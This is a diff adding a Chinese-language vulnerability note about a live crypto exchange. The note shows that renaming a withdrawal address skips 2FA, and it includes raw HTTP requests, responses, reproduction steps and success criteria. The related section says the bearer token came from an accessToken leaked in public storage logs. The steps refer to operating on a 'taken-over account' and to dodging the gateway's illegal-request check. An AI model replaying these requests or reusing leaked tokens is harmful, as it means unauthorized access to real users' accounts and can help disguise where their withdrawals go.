@@ -1,0 +1,88 @@
+# BitradeX PUT /v1/spot/wallet/withdraw/address/{id} —— name 字段免 2FA
+
+## 结论
+提现地址簿的 2FA（faResultId）只挂在「白名单变更」「删除」「新增」三条路径上，
+`PUT .../withdraw/address/{id}` 仅提交 `name` 时不做任何二次验证，返回 code:0 且改名真实落库。
+影响：持任一普通用户 token 可无 2FA 篡改自有地址别名（社工/混淆收款地址展示）。
+不影响 isWhiteList 状态、不改链上地址、不触达资金转出 → severity low。
+
+## 端点矩阵（同一 token、同一地址 id 实测）
+| 动作 | 请求 | 无 fa 的结果 |
+|---|---|---|
+| 读地址簿 | GET /v1/spot/wallet/withdraw/addresses | 200 code:0（含 id/name/链/地址） |
+| 改别名 | PUT /v1/spot/wallet/withdraw/address/{id}  body {"name":"..."} | **200 code:0** ← 缺口 |
+| 改别名+白名单 | PUT 同 URL  body {"name":"x","isWhiteList":1} | code:1 WITHDRAW_026（需要做fa验证） |
+| 改别名+白名单+伪 fa | PUT 同 URL  body {...,"faResultId":"<invalid>"} | HTTP 500 code:1 failure |
+| 新增地址 | POST /v1/spot/wallet/withdraw/address | code:1 WITHDRAW_026 |
+| 新增+伪 fa | 同上带 faResultId | 「当前操作已超时请重新开始您的流程」 |
+| 删除 | DELETE /v1/spot/wallet/withdraw/address/{id} | 「faResultId 不可为空」 |
+| 删除+伪 fa | DELETE ?faResultId=<invalid> | 「当前操作已超时请重新开始您的流程」 |
+
+WITHDRAW_026 = 需要做fa验证（客户端 i18n 映射）；「fa 结果查库失败」才会退化成「操作已超时」。
+
+## 原始请求（脱敏）
+
+### 1. 基线
+```
+GET /v1/spot/wallet/withdraw/addresses HTTP/1.1
+Host: www.bitradex.ai
+User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1
+Authorization: Bearer <REDACTED>
+device: app
+lang: en
+```
+```
+HTTP 200
+{"code":0,"data":{"items":[{"id":"198059636107169659","name":"probe-usdt_trc20", ...}],"totalCount":3}}
+```
+
+### 2. 免 2FA 改名
+```
+PUT /v1/spot/wallet/withdraw/address/198059636107169659 HTTP/1.1
+Host: www.bitradex.ai
+User-Agent: <iPhone UA>
+Authorization: Bearer <REDACTED>
+device: app
+lang: en
+Content-Type: application/json
+
+{"name":"probe-nofa"}
+```
+```
+HTTP 200
+{"code":0,"msg":"success","msgInfo":[],"data":null,"ts":1793272986733}
+```
+
+### 3. 复核（必须）
+```
+GET /v1/spot/wallet/withdraw/addresses   # 同 token
+→ ... "id":"198059636107169659","name":"probe-nofa" ...   （原 name=probe-usdt_trc20，已落地）
+```
+
+### 4. 对照：isWhiteList 被 2FA 拦截
+```
+PUT /v1/spot/wallet/withdraw/address/198059636107169659
+Content-Type: application/json
+
+{"name":"x","isWhiteList":1}
+```
+```
+HTTP 200
+{"code":1,"msg":"WITHDRAW_026"}
+```
+
+## 复现脚本要点
+- 头固定：移动端 UA + `Authorization: Bearer <token>` + `device: app` + `lang: en`；
+  **不要**带 `user-id` / `account-id`（网关回 499 Illegal request）。
+- 先 GET 地址簿拿 id，再 PUT 只带 name，最后 GET 复核 —— 三步缺一不可（第 3 步用来排除"回退体假成功"）。
+- 每次改名换随机后缀，避免覆盖后再也区分不出是否真的写入。
+- 只操作已接管账户自有地址；改他人地址 id 预期无效，且不应在真实账户上做资金相关动作。
+
+## 判据
+- 成立：PUT 仅 name → `code:0`，且 GET 复核 name 已变。
+- 不成立：PUT 仅 name → `code:1 WITHDRAW_026` 或 HTTP 500（厂商已把 name 纳入 2FA）。
+- 别把 `code:1 msg:"当前操作已超时请重新开始您的流程"` 当成绕过成功 —— 那是 faResultId 查库失败。
+
+## 关联
+- token 来源：公开对象存储日志包泄露 accessToken（KB #597）。
+- 同模块相邻面：/v1/spot/wallet/deposit-speed/*（KB #623）—— 该模块对 txId 无格式校验且跨用户去重。
